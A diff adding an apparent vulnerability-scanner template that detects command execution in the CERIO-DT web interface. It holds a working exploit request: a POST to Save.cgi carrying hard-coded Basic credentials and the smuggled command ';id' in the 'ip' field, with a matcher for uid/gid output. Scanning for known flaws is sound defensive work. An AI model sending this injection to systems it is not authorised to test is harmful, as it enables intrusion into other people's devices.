@@ -1,0 +1,32 @@
+id: cerio-dt-rce
+info:
+  name: CERIO-DT Interface - Command Execution
+  severity: critical
+  tags:
+  - cerio
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'POST /cgi-bin/Save.cgi?cgi=PING HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Authorization: Basic b3BlcmF0b3I6MTIzNA==
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    pid=2061&ip=127.0.0.1;id&times=1
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=([0-9(a-z)]+) gid=([0-9(a-z)]+)
+  - type: status
+    status:
+    - 200
